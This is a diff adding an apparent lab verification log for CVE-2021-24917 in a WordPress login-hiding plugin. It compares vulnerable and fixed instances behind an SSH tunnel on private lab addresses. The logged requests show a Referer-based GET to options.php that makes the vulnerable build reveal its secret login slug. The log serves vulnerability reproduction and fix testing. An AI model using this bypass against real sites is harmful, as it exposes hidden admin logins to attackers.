@@ -1,0 +1,46 @@
+# walkzz (192.168.153.136) -> SSH tunnel -> labtest ingress 127.0.0.1:18029/18030
+# tunnel: ssh -N -L 18029:127.0.0.1:18029 -L 18030:127.0.0.1:18030 labtest@192.168.153.141
+
+########## CVE-2021-24917__vuln (vuln) ingress http://127.0.0.1:18029 ##########
+--- readme Stable tag ---
+Stable tag: 1.9
+--- GET /wp-login.php ---
+HTTP/1.1 301 Moved Permanently
+Server: Apache/2.4.54 (Debian)
+Location: http://127.0.0.1:18029/-/-/-/-/-/-/-/-/-/-/
+--- GET /wp-admin/options.php (Referer=ingress) ---
+HTTP/1.1 302 Found
+Location: http://127.0.0.1:18029/?rqsecret&redirect_to=http%3A%2F%2F127.0.0.1%3A18029%2Frq-c1-random-referer&reauth=1
+--- GET /wp-admin/options.php (no Referer) ---
+HTTP/1.1 302 Found
+Location: http://127.0.0.1:18029/wp-admin/
+--- backend port leak check ---
+no backend-port leak
+
+########## CVE-2021-24917__fixed (fixed) ingress http://127.0.0.1:18030 ##########
+--- readme Stable tag ---
+Stable tag: 1.9.1
+--- GET /wp-login.php ---
+HTTP/1.1 301 Moved Permanently
+Server: Apache/2.4.54 (Debian)
+Location: http://127.0.0.1:18030/-/-/-/-/-/-/-/-/-/-/
+--- GET /wp-admin/options.php (Referer=ingress) ---
+HTTP/1.1 302 Found
+Location: http://127.0.0.1:18030/?404
+--- GET /wp-admin/options.php (no Referer) ---
+HTTP/1.1 302 Found
+Location: http://127.0.0.1:18030/?404
+--- backend port leak check ---
+no backend-port leak
+
+########## direct backend from walkzz (no tunnel) ##########
+curl: (7) Failed to connect to 192.168.153.141 port 18830 after 0 ms: Connection refused
+http://192.168.153.141:18830/ -> 000 (Failed to connect to 192.168.153.141 port 18830 after 0 ms: Connection refused)
+curl: (7) Failed to connect to 192.168.153.141 port 18831 after 0 ms: Connection refused
+http://192.168.153.141:18831/ -> 000 (Failed to connect to 192.168.153.141 port 18831 after 0 ms: Connection refused)
+
+########## listeners on walkzz ##########
+LISTEN 0      128        127.0.0.1:18030      0.0.0.0:*          
+LISTEN 0      128        127.0.0.1:18029      0.0.0.0:*          
+LISTEN 0      128            [::1]:18029         [::]:*          
+LISTEN 0      128            [::1]:18030         [::]:*          
